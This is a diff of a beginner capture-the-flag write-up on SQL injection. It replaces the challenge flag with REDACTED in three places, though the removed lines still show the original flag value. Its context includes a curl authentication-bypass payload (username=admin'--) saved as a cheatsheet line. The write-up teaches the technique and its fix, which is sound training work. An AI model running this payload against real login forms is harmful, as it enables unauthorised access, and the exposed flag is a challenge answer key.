@@ -94,7 +94,7 @@ curl -s -X POST --data-urlencode "username=admin'--" --data-urlencode "password=
 Expected output:
 
 ```html
-Welcome back user admin, safctf{30f33ad5be8abc02f034b5b266ff6b81}
+Welcome back user admin, safctf{REDACTED}
 ```
 
 **What to look for:** the word `Welcome` plus the flag right in the response.
@@ -132,7 +132,7 @@ row, and that we can choose which user we log in as.
 The flag appears directly in the HTTP response body after the successful login:
 
 ```
-safctf{30f33ad5be8abc02f034b5b266ff6b81}
+safctf{REDACTED}
 ```
 
 Copy it from the browser or from the curl output.
@@ -178,7 +178,7 @@ is boring and effective: never build queries with string concatenation.
 - `--` starts a SQL comment; it "deletes" the rest of the query.
 - Save to your cheatsheet:
   `curl -s -X POST --data-urlencode "username=admin'--" --data-urlencode "password=x" http://TARGET/`
-- **Flag:** `safctf{30f33ad5be8abc02f034b5b266ff6b81}`
+- **Flag:** `safctf{REDACTED}`
 
 Nice work — you just exploited your first SQL injection. That skill shows up in
 almost every CTF you will ever play.
